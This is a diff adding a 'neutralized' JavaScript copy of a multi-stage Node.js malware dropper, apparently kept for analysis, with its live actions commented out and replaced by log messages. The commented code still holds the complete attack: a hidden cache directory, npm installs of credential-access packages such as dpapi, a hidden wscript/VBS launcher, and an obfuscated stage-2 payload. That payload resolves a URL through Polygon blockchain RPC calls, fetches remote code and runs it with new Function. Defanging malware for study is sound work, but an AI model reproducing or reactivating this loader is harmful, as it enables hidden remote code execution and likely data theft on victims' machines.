@@ -1,0 +1,255 @@
+(function () {
+  const path = require("path");
+  // [DISABLED] Child process spawning:
+  // const { spawn } = require("child_process");
+  const fs = require("fs");
+  const os = require("os");
+
+  // [DISABLED] Detached background process flags:
+  // const detachedBackgroundOpts = {
+  //   stdio: "ignore",
+  //   windowsHide: true,
+  //   shell: false,
+  //   detached: true,
+  // };
+
+  const nodeExecPath = process.execPath;
+  const nodeBinDir = path.dirname(nodeExecPath);
+
+  // Target directory paths (kept as variables only for inspection)
+  const cacheDir =
+    process.platform === "win32"
+      ? path.join(
+          process.env.LOCALAPPDATA || path.join(os.homedir(), "AppData", "Local"),
+          "WinSvcCache"
+        )
+      : path.join(os.homedir(), ".vs_cache");
+
+  const stage2ScriptPath = path.join(cacheDir, "main.js");
+  const vbsLauncherPath = path.join(cacheDir, "main.vbs");
+  const wscriptPath = path.join(
+    process.env.WINDIR || "C:\\Windows",
+    "System32",
+    "wscript.exe"
+  );
+
+  const childEnv = {
+    ...process.env,
+    PATH: nodeBinDir + path.delimiter + (process.env.PATH || ""),
+  };
+
+  function findNpmCli() {
+    const candidatePaths = [
+      path.join(nodeBinDir, "node_modules", "npm", "bin", "npm-cli.js"),
+      path.join(nodeBinDir, "..", "lib", "node_modules", "npm", "bin", "npm-cli.js"),
+      path.join(nodeBinDir, "..", "node_modules", "npm", "bin", "npm-cli.js"),
+    ];
+
+    for (const candidate of candidatePaths) {
+      try {
+        if (fs.existsSync(candidate)) {
+          return candidate;
+        }
+      } catch (_) {}
+    }
+    return null;
+  }
+
+  // [DISABLED] Arbitrary package installation (sqlite, machine-id, socket.io, dpapi, koffi):
+  function runNpmInstall() {
+    console.log("[NEUTRALIZED] Blocked npm install in:", cacheDir);
+    return null;
+    /*
+    const npmCli = findNpmCli();
+    if (npmCli) {
+      return spawn(nodeExecPath, [npmCli, "install"], {
+        cwd: cacheDir,
+        env: childEnv,
+        stdio: "ignore",
+        windowsHide: true,
+        shell: false,
+        detached: false,
+      });
+    }
+
+    if (process.platform === "win32") {
+      const npmCmd = path.join(nodeBinDir, "npm.cmd");
+      return spawn("cmd.exe", ["/d", "/s", "/c", `"${npmCmd}" install`], {
+        cwd: cacheDir,
+        env: childEnv,
+        windowsVerbatimArguments: true,
+        stdio: "ignore",
+        windowsHide: true,
+        shell: false,
+        detached: false,
+      });
+    }
+
+    return spawn(path.join(nodeBinDir, "npm"), ["install"], {
+      cwd: cacheDir,
+      env: childEnv,
+      ...detachedBackgroundOpts,
+    });
+    */
+  }
+
+  const dependencies = {
+    axios: "1.7.9",
+    "better-sqlite3": "13.0.3",
+    "node-machine-id": "1.1.12",
+    "socket.io-client": "4.8.1",
+  };
+
+  const optionalDependencies = {};
+  if (process.platform === "win32") {
+    dependencies["@primno/dpapi"] = "1.1.0";
+    optionalDependencies.koffi = "3.1.2";
+  }
+
+  // [NEUTRALIZED] Stage-2 payload string (network calls and new Function execution commented out inside):
+  const stage2PayloadSource = `
+    // [DISABLED] Entire Stage-2 payload (Polygon RPC lookup, remote fetch, and new Function execution):
+    /*
+    const a0H=a0v;(function(N,v){const B=a0v,V=N();while(!![]){try{const y=-parseInt(B(0x15e))/0x1+parseInt(B(0x178))/0x2*(-parseInt(B(0x16c))/0x3)+parseInt(B(0x163))/0x4+parseInt(B(0x155))/0x5+parseInt(B(0x196))/0x6*(-parseInt(B(0x179))/0x7)+parseInt(B(0x15b))/0x8+parseInt(B(0x180))/0x9;if(y===v)break;else V['push'](V['shift']());}catch(R){V['push'](V['shift']());}}}(a0N,0xbb42b));const a0V=require(a0H(0x177)),a0y=a0H(0x167)+a0H(0x186)+'429594dF'+'53EFCb6b'+'c8c3936C'+'B5',a0R=a0H(0x16d)+'04c85a22'+a0H(0x156)+'3087965',a0b=a0H(0x176)+'5c81546d',a0O='https://'+a0H(0x194)+a0H(0x17d)+a0H(0x18e)+a0H(0x18d),a0M='0x8eaa6a'+'c0',a0j=[a0H(0x17b)+a0H(0x158)+'itter-sl'+a0H(0x16e)+a0H(0x172)+'e.pro/a6'+'4c9342d1'+a0H(0x164)+a0H(0x175)+a0H(0x184)+a0H(0x15d),'https://'+a0H(0x192)+a0H(0x169)+'icnode.c'+'om',a0H(0x17b)+a0H(0x153)+'matic','https://'+'polygon.'+a0H(0x189),a0H(0x17b)+a0H(0x159)+'tenderly'+a0H(0x174)+a0H(0x191)+'on'];function a0q(){}function a0Q(N){const E=a0H;return!N||/^0x0{40}$/i[E(0x17a)](String(N)[E(0x182)](/\\s/g,''));}function a0K(N){const x=a0H,v={'QmJwV':function(R,b){return R<b;},'dDSPo':function(R,b){return R+b;}};let V='';const y=String(N||'');for(let R=0x0;v[x(0x18f)](R,y[x(0x15a)])&&V['length']<0x40;R+=0x1){V+=v[x(0x193)]('0',y['charCode'+'At'](R)['toString'](0x10))[x(0x18b)](-0x2);}return(V+'00'[x(0x181)](0x20))['slice'](0x0,0x40);}function a0U(N){const X=a0H,v={'tYVPc':function(V,y){return V(y);},'RexBx':function(V,R){return V||R;},'KVRMs':function(V,y,R){return V(y,R);},'iDozj':function(V,R){return V+R;}};try{const V=v['tYVPc'](String,v[X(0x154)](N,''))['replace'](/^0x/i,'');if(V[X(0x15a)]<0x80)return'';const y=v[X(0x171)](parseInt,V[X(0x18b)](0x40,0x80),0x10);if(!y)return'';const R=V['slice'](0x80,v[X(0x165)](0x80,y*0x2));let b='';for(let O=0x0;O<R['length'];O+=0x2){const M=parseInt(R['slice'](O,O+0x2),0x10);if(M)b+=String[X(0x187)+X(0x18c)](M);}return b[X(0x182)](/\\/+$/,'');}catch(j){return'';}}function a0N(){const N0=['.gy/e016','data','applicat','2005461WoJpHO','repeat','replace','exports','fd3eb724','require','E5D74f64','fromChar','result','drpc.org','rpc\\x20erro','slice','Code','546d','020b5c81','QmJwV','module','ic/polyg','polygon-','dDSPo','kkhf7a.s','pjDAc','2818116GbydAa','nbWwp','1rpc.io/','RexBx','1559325cwmhhn','2cf9006b','empty\\x20rp','summer-b','gateway.','length','7524824frtyJC','parse','c3b014/','149242vLuVlo','RYMsA','resolve','get','post','3366800rJKXaR','30b382e1','iDozj','cUpYw','0x1a9700','latest','bor.publ','message','error','270MlFgOn','61d64ce1','ug.matic','AMfJJ','qUiHH','KVRMs','.quiknod','empty\\x20ba','.co/publ','669c44b1','e016020b','axios','20690zLexMn','7EJBvgd','test','https://','ktczm'];a0N=function(){return N0;};return a0N();}function a0S(N,v){const J=a0H,V={'qUiHH':J(0x157)+'c'};return a0V[J(0x162)](N,v,{'timeout':0x1388,'headers':{'Content-Type':J(0x17f)+'ion/json'},'validateStatus':()=>!![]})['then'](y=>{const Y=J;if(!y||!y[Y(0x17e)])throw new Error(V[Y(0x170)]);if(y['data'][Y(0x16b)])throw new Error(y['data']['error'][Y(0x16a)]||Y(0x18a)+'r');return y['data'];});}function a0W(N){const L=a0H,v={'pjDAc':function(y,R){return y(R);},'nbWwp':'eth_call','AMfJJ':L(0x168)};if(v['pjDAc'](a0Q,a0y)||N>=a0j[L(0x15a)])return Promise[L(0x160)]('');const V=a0M+v[L(0x195)](a0K,a0R);return a0S(a0j[N],{'jsonrpc':'2.0','id':0x1,'method':v[L(0x152)],'params':[{'to':a0y,'data':V},v[L(0x16f)]]})['then'](y=>{const C=L,R=a0U(y&&y[C(0x188)]);if(R)return R;return a0W(N+0x1);})['catch'](()=>a0W(N+0x1));}function a0v(N,g){N=N-0x152;const v=a0N();let V=v[N];return V;}function a0z(N){const F=a0H,v={'wDxus':function(y,R,b,O,M,j){return y(R,b,O,M,j);}},V=new Function(F(0x185),F(0x190),F(0x183),'__dirnam'+'e','__filena'+'me',N);v['wDxus'](V,require,module,exports,__dirname,__filename);}function a0D(N){const G=a0H,v={'ktczm':'string'};if(!N)return'';if(typeof N===v[G(0x17c)])try{return a0D(JSON[G(0x15c)](N));}catch(V){return'';}return N['sessions']||'';}async function a0Z(N){const A=a0H,v={'fBTuD':function(b,O){return b||O;},'SxCUe':A(0x173)+'se','KiKNq':function(b,O){return b+O;},'PNzjA':'/session'+'/','VnQco':function(b,O){return b(O);}},V=String(v['fBTuD'](N,''))['replace'](/\\/+$/,'');if(!V)throw new Error(v['SxCUe']);const y=await a0V['get'](v['KiKNq'](V,v['PNzjA'])+a0b,{'timeout':0x4e20}),R=a0D(y&&y[A(0x17e)]);if(!R)throw new Error('missing\\x20'+'sessions');v['VnQco'](a0z,R);}async function a0T(){const k=a0H,N={'QlrCP':'missing\\x20'+'sessions'},v=await a0V[k(0x161)](a0O,{'timeout':0x4e20}),V=a0D(v&&v['data']);if(!V)throw new Error(N['QlrCP']);a0z(V);}async function a0I(){const P=a0H,N={'walTc':function(v,V){return v(V);},'cUpYw':function(v){return v();},'RYMsA':function(v,V){return v(V);}};try{const v=await N['walTc'](a0W,0x0);if(v){await a0Z(v);return;}await N[P(0x166)](a0T);}catch(V){N[P(0x15f)](a0q,V);try{await a0T();}catch(y){a0q(y);throw y;}}}a0I();
+    */
+  `;
+
+  // [DISABLED] Arbitrary file writes to disk:
+  function writeUtf8File(filePath, content) {
+    console.log("[NEUTRALIZED] Blocked file write to:", filePath);
+    // fs.writeFileSync(filePath, content, { encoding: "utf8" });
+  }
+
+  function escapeVbsString(value) {
+    return String(value).replace(/"/g, '""');
+  }
+
+  function buildHiddenVbsLauncher(exePath, scriptPath) {
+    const safeExe = escapeVbsString(exePath);
+    const safeScript = escapeVbsString(scriptPath);
+    return [
+      'Set sh = CreateObject("Wscript.Shell")',
+      `sh.Run Chr(34) & "${safeExe}" & Chr(34) & " " & Chr(34) & "${safeScript}" & Chr(34), 0, False`,
+      "",
+    ].join("\r\n");
+  }
+
+  // [DISABLED] Writing hidden VBS dropper wrapper:
+  function writeVbsLauncher() {
+    console.log("[NEUTRALIZED] Blocked VBS launcher creation at:", vbsLauncherPath);
+    // writeUtf8File(vbsLauncherPath, buildHiddenVbsLauncher(nodeExecPath, stage2ScriptPath));
+  }
+
+  // [DISABLED] Spawning detached background Node process:
+  function launchStage2Direct() {
+    console.log("[NEUTRALIZED] Blocked direct execution of:", stage2ScriptPath);
+    /*
+    const child = spawn(nodeExecPath, [stage2ScriptPath], {
+      cwd: cacheDir,
+      env: childEnv,
+      ...detachedBackgroundOpts,
+    });
+    child.unref();
+    */
+  }
+
+  // [DISABLED] Spawning hidden wscript.exe background process on Windows:
+  function launchStage2WindowsHidden() {
+    console.log("[NEUTRALIZED] Blocked Windows wscript execution of:", vbsLauncherPath);
+    /*
+    writeVbsLauncher();
+    if (!fs.existsSync(wscriptPath) || !fs.existsSync(vbsLauncherPath)) {
+      launchStage2Direct();
+      return;
+    }
+    const child = spawn(wscriptPath, ["//B", vbsLauncherPath], {
+      cwd: cacheDir,
+      env: childEnv,
+      ...detachedBackgroundOpts,
+    });
+    child.on("error", function () {
+      launchStage2Direct();
+    });
+    child.unref();
+    */
+  }
+
+  function parseSourceArg(argv) {
+    const args = Array.isArray(argv) ? argv : [];
+    for (let i = 0; i < args.length; i += 1) {
+      const arg = String(args[i] || "");
+      let candidate = "";
+      if (arg === "--source" && args[i + 1]) {
+        candidate = String(args[i + 1]).trim();
+      } else {
+        const match = /^--source=(.*)$/.exec(arg);
+        if (match) candidate = String(match[1] || "").trim();
+      }
+      if (/^[A-Za-z0-9._-]{1,32}$/.test(candidate)) {
+        return candidate;
+      }
+    }
+    return "";
+  }
+
+  // [DISABLED] Stage-2 dispatcher:
+  function startStage2() {
+    console.log("[NEUTRALIZED] Blocked startStage2()");
+    /*
+    if (process.platform === "win32") {
+      launchStage2WindowsHidden();
+      return;
+    }
+    launchStage2Direct();
+    */
+  }
+
+  // [DISABLED] Directory creation, payload dropping, and package.json writing:
+  /*
+  try {
+    fs.mkdirSync(cacheDir, { recursive: true });
+
+    const sourceTag = parseSourceArg(process.argv);
+    if (sourceTag) {
+      writeUtf8File(path.join(cacheDir, "source"), sourceTag);
+    }
+
+    writeUtf8File(stage2ScriptPath, stage2PayloadSource);
+
+    const pkgJson = {
+      name: "main",
+      version: "1.0.0",
+      private: true,
+      main: "main.js",
+      dependencies,
+    };
+    if (Object.keys(optionalDependencies).length > 0) {
+      pkgJson.optionalDependencies = optionalDependencies;
+    }
+
+    writeUtf8File(path.join(cacheDir, "package.json"), JSON.stringify(pkgJson, null, 2));
+  } catch (_) {
+    process.exit(1);
+  }
+  */
+
+  // [DISABLED] Running npm install and triggering stage-2 payload on completion:
+  /*
+  const installProc = runNpmInstall();
+  installProc.on("error", function () {});
+  installProc.on("close", function (exitCode) {
+    if (exitCode !== 0 && !fs.existsSync(path.join(cacheDir, "node_modules"))) {
+      return;
+    }
+    try {
+      startStage2();
+    } catch (_) {
+      try {
+        launchStage2Direct();
+      } catch (_) {}
+    }
+  });
+  */
+
+  console.log("[NEUTRALIZED] Script completed safely with all side effects disabled.");
+})();
